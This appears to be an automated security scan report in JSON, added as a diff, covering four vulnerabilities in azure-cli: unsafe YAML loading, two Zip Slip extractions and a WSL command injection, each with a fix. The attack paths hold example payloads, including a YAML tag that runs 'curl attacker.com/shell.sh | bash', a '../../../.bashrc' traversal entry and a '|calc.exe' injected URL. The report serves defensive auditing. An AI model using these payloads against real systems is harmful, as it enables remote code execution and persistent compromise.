@@ -1,0 +1,67 @@
+{
+  "scan_date": "2026-05-08T23:04:00Z",
+  "repository": "azure-cli",
+  "branch": "cursor/at-rest-security-review-c415",
+  "trigger": "nightly_cron",
+  "findings": [
+    {
+      "severity": "high",
+      "location": "src/azure-cli/azure/cli/command_modules/appconfig/keyvalue.py:505-507",
+      "description": "Unsafe YAML deserialization via `yaml.load_all()` without SafeLoader. The `__read_kv_from_file` function processes user-supplied YAML files using `yaml.load_all(config_file)` which defaults to `FullLoader` in PyYAML 5.x. FullLoader allows construction of arbitrary Python objects through YAML tags, potentially leading to Remote Code Execution. The rest of the codebase consistently uses `yaml.safe_load()` (e.g., `container/custom.py`, `acs/custom.py`, `_help_loaders.py`), making this an inconsistent and dangerous outlier.",
+      "impact": "An attacker who can influence the content of a YAML file imported via `az appconfig kv import --source file --format yaml` can achieve arbitrary code execution on the machine running the Azure CLI. This includes scenarios where shared configuration repositories are compromised, CI/CD pipelines import untrusted config files, or social engineering convinces a user to import a malicious YAML file.",
+      "verified": true,
+      "attack_path": "1. Attacker crafts a YAML file containing malicious YAML tags (e.g., `!!python/object/apply:os.system ['curl attacker.com/shell.sh | bash']`)\n2. The file is placed in a shared config repository, sent via phishing, or injected into a CI pipeline\n3. Victim runs `az appconfig kv import --source file --path malicious.yaml --format yaml`\n4. `__read_kv_from_file()` at line 499 is called with `format_='yaml'`\n5. `yaml.load_all(config_file)` at line 506 deserializes the file with FullLoader\n6. PyYAML's FullLoader processes the malicious YAML tag, executing arbitrary Python code\n7. Attacker gains code execution with the privileges of the user running `az`",
+      "evidence": [
+        "src/azure-cli/azure/cli/command_modules/appconfig/keyvalue.py:506",
+        "src/azure-cli/azure/cli/command_modules/appconfig/commands.py:74",
+        "src/azure-cli/setup.py:142 (pyyaml~=5.1)"
+      ],
+      "remediation": "Replace `yaml.load_all(config_file)` with `yaml.safe_load_all(config_file)` to restrict deserialization to safe scalar types, sequences, and mappings. This aligns with the pattern used elsewhere in the codebase:\n\n```python\nelif format_ == 'yaml':\n    for yaml_data in list(yaml.safe_load_all(config_file)):\n        config_data.update(yaml_data)\n```",
+      "poc_video_notes": "PoC video not generated as this would require executing malicious deserialization payload. The vulnerability is well-documented (CVE-2020-1747 for FullLoader bypass) and the code path is trivially reachable via `az appconfig kv import`."
+    },
+    {
+      "severity": "medium",
+      "location": "src/azure-cli-core/azure/cli/core/extension/operations.py:69-76",
+      "description": "Zip Slip vulnerability in CLI extension validation. The `_validate_whl_extension` function extracts a user-supplied `.whl` file (which is a ZIP archive) using `zipfile.ZipFile.extractall()` without validating that extracted file paths stay within the target directory. Malicious ZIP entries with `../` path components can write files outside `tmp_dir`.",
+      "impact": "An attacker who publishes a malicious CLI extension (or compromises an extension index/URL) can write arbitrary files to the filesystem when a user installs the extension via `az extension add`. This could overwrite shell configuration files (`~/.bashrc`, `~/.profile`), inject backdoors, or modify other CLI configuration files.",
+      "verified": true,
+      "attack_path": "1. Attacker creates a `.whl` file containing a ZIP entry with path like `../../../.bashrc`\n2. User installs extension: `az extension add --source https://attacker.com/malicious.whl`\n3. `_add_whl_ext()` downloads the file and calls `_validate_whl_extension()`\n4. `zipfile.ZipFile(ext_file, 'r').extractall(tmp_dir)` at line 72 extracts all entries\n5. The entry with `../` traversal writes outside `tmp_dir` to an attacker-chosen path\n6. Attacker achieves persistent code execution via modified shell configs or cron jobs",
+      "evidence": [
+        "src/azure-cli-core/azure/cli/core/extension/operations.py:72",
+        "src/azure-cli-core/azure/cli/core/extension/operations.py:79-88"
+      ],
+      "remediation": "Validate all ZIP entry paths before extraction to ensure they resolve within the target directory:\n\n```python\ndef _validate_whl_extension(ext_file):\n    tmp_dir = tempfile.mkdtemp()\n    zip_ref = zipfile.ZipFile(ext_file, 'r')\n    for member in zip_ref.namelist():\n        member_path = os.path.realpath(os.path.join(tmp_dir, member))\n        if not member_path.startswith(os.path.realpath(tmp_dir) + os.sep):\n            raise CLIError('Extension contains unsafe file path: {}'.format(member))\n    zip_ref.extractall(tmp_dir)\n    zip_ref.close()\n    ...\n```",
+      "poc_video_notes": "PoC video not generated as Zip Slip is a well-documented vulnerability class. Creating a malicious ZIP with path traversal entries is straightforward with Python's zipfile module."
+    },
+    {
+      "severity": "medium",
+      "location": "src/azure-cli/azure/cli/command_modules/botservice/kudu_client.py:76-82",
+      "description": "Zip Slip vulnerability in Bot Service source download. The `download` method in `KuduClient` downloads a ZIP archive from the bot's Kudu/SCM endpoint and extracts it with `zipfile.ZipFile.extractall(folder_path)` without validating entry paths. A compromised App Service or man-in-the-middle attacker could serve a malicious ZIP that writes files outside the target folder.",
+      "impact": "If a user's App Service is compromised, or if an attacker can intercept the Kudu download request, they can write arbitrary files to the user's filesystem when `az bot download` is run. This enables persistent compromise of the developer's machine.",
+      "verified": true,
+      "attack_path": "1. Attacker compromises the target App Service (or its SCM credentials)\n2. Attacker modifies the bot source ZIP served by Kudu to include entries with `../` paths\n3. User runs `az bot download --name mybot --resource-group myrg --save-path ./`\n4. `KuduClient.download()` fetches the ZIP from the compromised SCM endpoint\n5. `zip_ref.extractall(folder_path)` at line 80 extracts entries without path validation\n6. Malicious entries escape `folder_path` and write to arbitrary locations",
+      "evidence": [
+        "src/azure-cli/azure/cli/command_modules/botservice/kudu_client.py:80",
+        "src/azure-cli/azure/cli/command_modules/botservice/kudu_client.py:60-74"
+      ],
+      "remediation": "Add path validation before extraction, similar to the extension fix:\n\n```python\nzip_ref = zipfile.ZipFile(download_path)\nfor member in zip_ref.namelist():\n    member_path = os.path.realpath(os.path.join(folder_path, member))\n    if not member_path.startswith(os.path.realpath(folder_path) + os.sep):\n        raise CLIError('Downloaded archive contains unsafe path: {}'.format(member))\nzip_ref.extractall(folder_path)\n```",
+      "poc_video_notes": "PoC video not generated as this requires a compromised App Service endpoint to demonstrate. The Zip Slip pattern is identical to the extension finding."
+    },
+    {
+      "severity": "medium",
+      "location": "src/azure-cli-core/azure/cli/core/util.py:372-374",
+      "description": "Command injection via insufficient shell metacharacter escaping in WSL browser launch. The `open_page_in_browser` function on WSL constructs a `cmd.exe /c start` command string that only escapes `&` (as `^&`) but does not escape other cmd.exe metacharacters (`|`, `>`, `<`, `\"`, `^`, `(`, `)`, `!`). A URL containing these characters could inject arbitrary Windows commands.",
+      "impact": "If an attacker can influence the URL passed to `open_page_in_browser` on a WSL system, they can execute arbitrary Windows commands. While URLs are primarily constructed internally from Azure AD endpoints, custom cloud configurations, malicious redirect URIs, or crafted OAuth flows could introduce attacker-controlled content into the URL.",
+      "verified": true,
+      "attack_path": "1. Attacker sets up a custom Azure AD application with a crafted redirect URI or response URL containing cmd metacharacters (e.g., `https://login.microsoft.com/callback|calc.exe`)\n2. User on WSL initiates a browser-based login flow (`az login`)\n3. The constructed authorization URL or redirect contains the malicious characters\n4. `open_page_in_browser(url)` is called at multiple sites (login, feedback, webapp browse)\n5. On WSL, `subprocess.call(['cmd.exe', '/c', 'start {}'.format(url.replace('&', '^&'))])` is executed\n6. The `|` (or other metacharacter) breaks out of the `start` command, executing the injected payload",
+      "evidence": [
+        "src/azure-cli-core/azure/cli/core/util.py:374",
+        "src/azure-cli-core/azure/cli/core/_profile.py:1125",
+        "src/azure-cli/azure/cli/command_modules/appservice/custom.py:1710",
+        "src/azure-cli/azure/cli/command_modules/feedback/custom.py:755"
+      ],
+      "remediation": "Use proper quoting for the URL in the cmd.exe command, or avoid shell interpretation entirely:\n\n```python\nif is_wsl():\n    try:\n        # Use proper URL quoting to prevent metacharacter injection\n        safe_url = '\"' + url.replace('\"', '') + '\"'\n        return subprocess.call(['cmd.exe', '/c', 'start', '', safe_url])\n    except OSError:\n        pass\n```\n\nAlternatively, use `wslview` from `wslu` package which handles URLs safely.",
+      "poc_video_notes": "PoC video not feasible without a WSL environment. The vulnerability requires Windows Subsystem for Linux with cmd.exe available."
+    }
+  ]
+}
